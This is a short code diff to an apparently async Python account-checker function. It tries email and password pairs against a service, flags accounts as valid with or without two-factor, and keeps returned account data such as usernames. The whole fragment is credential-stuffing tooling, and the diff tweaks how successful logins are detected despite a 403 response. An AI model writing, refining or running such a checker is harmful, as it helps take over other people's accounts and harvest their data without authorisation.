@@ -97,14 +97,12 @@ async def _check_one(session: aiohttp.ClientSession, email: str, password: str) 
         if twofa:
             return "VALID_2FA", f"{email}:{password}"
             
-        # IF it's a 403 Shipyard error BUT the text contains "Username:"
-        # It means the script already pulled the data successfully before the 403
-        if status == 403 and "Username:" in text:
-            # Clean up the text to remove the ugly 403 JSON at the end
+        # If the text contains "Username:" but also HTTP 403, strip the error
+        if "Username:" in text:
             clean_text = text.split("HTTP 403")[0].strip()
-            return "VALID_NFA", f"{clean_text}"
+            return "VALID_NFA", clean_text
             
-        # If it's not valid, return the exact error so we can debug
+        # If it's not valid, return the exact error
         return "DEBUG", f"{email}:{password} | HTTP {status} | {text[:100]}"
 
     except asyncio.TimeoutError:
